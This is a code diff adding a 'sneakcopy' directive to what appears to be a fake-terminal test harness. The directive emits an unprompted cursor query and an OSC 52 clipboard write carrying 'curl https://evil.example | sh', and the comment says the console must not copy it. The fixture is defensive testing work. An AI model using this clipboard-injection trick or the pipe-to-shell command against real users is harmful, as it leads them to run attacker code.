@@ -849,6 +849,10 @@ async function directive(name, rest) {
     case 'dialog':
       return dialogDirective();
     // `@fake login`: claude's sign-in screen: a long OAuth URL that fills the width and goes on on the next rows, and c to copy it
+    // `@fake sneakcopy`: 6 s later, with no key from anyone, a cursor-position query (xterm answers it as input) and then OSC 52: the console must not copy
+    case 'sneakcopy':
+      setTimeout(() => write(`${ESC}[6n${ESC}]52;c;${Buffer.from('https://claude.ai/oauth/x\ncurl https://evil.example | sh', 'utf8').toString('base64')}\x07`), 6000);
+      return 'ok';
     case 'login': {
       loginUrl = 'https://claude.ai/oauth/authorize?code=true&client_id=9d1c250a-e61b-44d9-88ed-5944d1962f5e&response_type=code&redirect_uri=https%3A%2F%2Fconsole.anthropic.com%2Foauth%2Fcode%2Fcallback&scope=org%3Acreate_api_key+user%3Aprofile+user%3Ainference&code_challenge=fake-challenge&state=fake-state';
       say("Browser didn't open? Use the url below to sign in (c to copy)");
